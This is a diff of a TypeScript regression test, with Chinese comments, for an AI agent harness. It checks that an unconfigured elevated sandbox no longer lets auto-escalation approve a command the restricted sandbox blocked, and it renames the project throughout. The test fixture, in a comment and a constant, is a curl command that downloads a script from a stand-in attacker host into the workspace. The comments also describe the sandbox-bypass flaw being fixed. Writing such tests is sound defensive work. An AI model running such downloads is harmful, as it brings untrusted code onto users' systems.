@@ -3,7 +3,7 @@
  *
  * 缺陷回顾：组合根把未配置的 `elevatedSandbox` 缺省成 `PolicySandbox`（黑名单，不是隔离）。
  * 基础沙箱是 `RestrictedSandbox` 时，「提权重试」反而放宽：`AutoEscalation` 只挡 5 个前缀，
- * 于是被 restricted 拒绝的 `curl http://evil.example/x.sh -o .omniharness/x.sh`
+ * 于是被 restricted 拒绝的 `curl http://evil.example/x.sh -o .attestkern/x.sh`
  * 会在提权后自动放行（下载并落盘到工作区，正是断网档要拦的行为）。
  *
  * 判据：
@@ -26,11 +26,11 @@ import { ConfigError } from '../../src/kernel/config/configError.ts';
 import { ToolGate } from '../../src/kernel/core/toolGate.ts';
 import { TOOL_NAMES } from '../../src/contracts/ports/tool/toolNames.ts';
 import type { ToolCall } from '../../src/contracts/ports/tool/tool.ts';
-import type { OmniHarnessConfig } from '../../src/contracts/ports/config/omniHarnessConfig.ts';
+import type { AttestConfig } from '../../src/contracts/ports/config/attestConfig.ts';
 import { MockModel, MemoryStorage } from '../../src/index.ts';
 
 /** 被测命令：restricted 档必须拦（curl 外联 + 落盘）。 */
-const CURL = 'curl http://evil.example/x.sh -o .omniharness/x.sh';
+const CURL = 'curl http://evil.example/x.sh -o .attestkern/x.sh';
 
 /** shell 调用夹具。 */
 const shellCallOf = (command: string): ToolCall => ({
@@ -42,8 +42,8 @@ const shellCallOf = (command: string): ToolCall => ({
 /** 以「restricted 基础沙箱 + auto 提权」装配最小配置。 */
 const configOf = (
   workspaceRoot: string,
-  extra: Partial<OmniHarnessConfig>,
-): OmniHarnessConfig => ({
+  extra: Partial<AttestConfig>,
+): AttestConfig => ({
   workspaceRoot,
   maxSteps: 4,
   model: new MockModel(),
@@ -55,7 +55,7 @@ const configOf = (
 });
 
 test('未配置 elevatedSandbox ⇒ 组合根缺省不可提权，curl 被拒（不再被 auto 提权放行）', async () => {
-  const workspaceRoot = mkdtempSync(join(tmpdir(), 'omni-elevated-'));
+  const workspaceRoot = mkdtempSync(join(tmpdir(), 'attestkern-elevated-'));
   try {
     const assembly = CorePortsAssembler.assembleCorePorts(configOf(workspaceRoot, {}));
     assert.equal(
@@ -87,7 +87,7 @@ test('未配置 elevatedSandbox ⇒ 组合根缺省不可提权，curl 被拒（
 });
 
 test('显式配置 elevatedSandbox 仍然生效（用户自主不被一刀切）', async () => {
-  const workspaceRoot = mkdtempSync(join(tmpdir(), 'omni-elevated-explicit-'));
+  const workspaceRoot = mkdtempSync(join(tmpdir(), 'attestkern-elevated-explicit-'));
   try {
     const assembly = CorePortsAssembler.assembleCorePorts(
       configOf(workspaceRoot, { elevatedSandbox: new PassthroughSandbox() }),
